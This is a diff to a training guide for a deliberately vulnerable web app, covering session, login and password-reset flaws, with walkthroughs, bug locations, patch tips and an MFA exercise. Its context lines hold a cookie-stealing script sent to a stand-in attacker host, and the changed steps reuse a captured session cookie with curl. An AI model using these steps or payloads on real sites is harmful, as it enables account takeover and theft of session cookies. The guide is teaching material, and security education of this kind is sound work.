@@ -236,7 +236,7 @@ You just stole alice's session without her password.
 
 ### Where the bug lives
 
-- [app/lib/session.ts](app/lib/session.ts) — `makeSessionId`.
+- [lib/session.ts](lib/session.ts) — `makeSessionId`.
 
 ### Patch tip
 
@@ -318,7 +318,7 @@ fetch("https://attacker.example/?c=" + document.cookie);
 
 ### Where the bug lives
 
-- [app/lib/session.ts](app/lib/session.ts) — `cookies().set(SESSION_COOKIE, sid, { path: "/" })`.
+- [lib/session.ts](lib/session.ts) — `cookies().set(SESSION_COOKIE, sid, { path: "/" })`.
 
 ### Patch tip
 
@@ -376,7 +376,7 @@ done
 ### Where the bug lives
 
 - [app/api/login/route.ts](app/api/login/route.ts) — distinct error returns.
-- [app/lib/auth.ts](app/lib/auth.ts) — `verifyCredentials` returns `no-such-user` vs `wrong-password`.
+- [lib/auth.ts](lib/auth.ts) — `verifyCredentials` returns `no-such-user` vs `wrong-password`.
 
 ### Patch tip
 
@@ -407,27 +407,26 @@ Two related bugs:
 - **No expiry**: long-lived sessions multiply leak impact. Use sliding (idle) and absolute expiry.
 - **Session fixation**: if the server doesn't issue a _new_ session id on login, an attacker who pre-set a known sid in the victim's browser (via a phishing link) is now logged in _as the victim_.
 
-### Exploit (session fixation walk-through)
+### Exploit (long-lived session walk-through)
 
-1. As an attacker, set a sid in your own browser by visiting:
-   `http://localhost:3000/dashboard?sid=Zml4ZWQtYnktYXR0YWNrZXI=` (decodes to "fixed-by-attacker", but any value works once we add it to `Session` table).
+1. Log alice in via the UI. Open DevTools → Application → Cookies and copy the `sid` value.
 
-   Easier reproduction: log alice in to capture a real id, then _don't log out_. Even after she clicks logout, a captured cookie may still be reusable depending on cleanup.
-
-2. Demonstrate longevity:
+2. Demonstrate longevity from a separate terminal (no browser cookies):
 
 ```bash
-# Get alice's sid from DevTools cookies, then:
+# Paste alice's sid here:
 SID="paste-here"
 curl -s "http://localhost:3000/api/me" -H "Cookie: sid=$SID"
 # alice's data — even minutes/hours later
 ```
 
-3. There is no expiry: that cookie is good until the row is deleted.
+3. There is no expiry: that cookie keeps working until the `Session` row is deleted by hand. In a real attack, anyone who steals the cookie once (XSS, shared machine, captured backup) owns the account indefinitely.
+
+4. Session fixation companion bug: because `createSession` doesn't rotate the id on login, an attacker who can plant a known `sid` in the victim's browser before they log in (via Lab 4's `?sid=` query bug, for instance) ends up sharing the victim's logged-in session.
 
 ### Where the bug lives
 
-- [app/lib/session.ts](app/lib/session.ts) — `createSession` doesn't set `maxAge` or rotate.
+- [lib/session.ts](lib/session.ts) — `createSession` doesn't set `maxAge` or rotate.
 - [prisma/schema.prisma](prisma/schema.prisma) — `Session` has no `expiresAt`.
 
 ### Patch tip
@@ -540,7 +539,7 @@ Now log in as admin / pwned123. You own the admin account.
 
 ### Where the bug lives
 
-- [app/lib/auth.ts](app/lib/auth.ts) — `makeResetToken` / `parseResetToken`.
+- [lib/auth.ts](lib/auth.ts) — `makeResetToken` / `parseResetToken`.
 - [app/api/reset/route.ts](app/api/reset/route.ts).
 
 ### Patch tip
@@ -580,11 +579,11 @@ Dependencies (`speakeasy` and `qrcode`) are already in `package.json`.
 
 #### Steps you implement
 
-1. **Add a route** `app/api/mfa/setup/route.ts` (GET). Authenticated. Generates `speakeasy.generateSecret({ name: "Ses5 Demo (" + user.username + ")" })`, saves `secret.base32` to `User.totpSecret`, returns the `otpauth_url` and a QR data-URL via `qrcode.toDataURL(url)`.
+1. **Add a route** `app/api/mfa/setup/route.ts` (POST — state-changing requests must not use GET). Authenticated via `getSessionUser()`. Generates `speakeasy.generateSecret({ name: "Ses5 Demo (" + user.username + ")" })`, saves `secret.base32` to `User.totpSecret`, returns the `otpauth_url` and a QR data-URL via `qrcode.toDataURL(url)`.
 
 2. **Add a UI page** `app/mfa/page.tsx` that calls the setup route and shows the QR.
 
-3. **Modify login** to require a `totp` field if `user.totpSecret` is set:
+3. **Modify login** to require a `totp` field if `user.totpSecret` is set. Don't forget to add the 6-digit code input to `app/login/page.tsx` and include it in the request body — otherwise login will always fail with "invalid 2fa" after enrollment.
 
    ```ts
    import speakeasy from "speakeasy";
